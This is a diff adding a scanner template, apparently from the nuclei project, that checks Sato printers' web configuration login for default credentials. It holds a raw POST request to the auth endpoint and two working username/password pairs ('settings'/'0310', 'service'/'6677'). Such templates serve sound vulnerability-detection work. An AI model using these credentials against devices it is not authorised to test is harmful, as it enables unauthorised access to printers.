@@ -1,0 +1,48 @@
+id: sato-default-login
+name: Sato - Default Login
+author: y0no
+severity: high
+description: Sato using default credentials was discovered.
+tags:
+- sato
+- default-login
+- printer
+- intrusive
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /WebConfig/lua/auth.lua HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Referer: {{BaseURL}}
+
+
+    group={{username}}&pw={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - settings
+    - service
+    password:
+    - '0310'
+    - '6677'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"r":0'
+    - groups":["user
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+  - type: status
+    status:
+    - 200
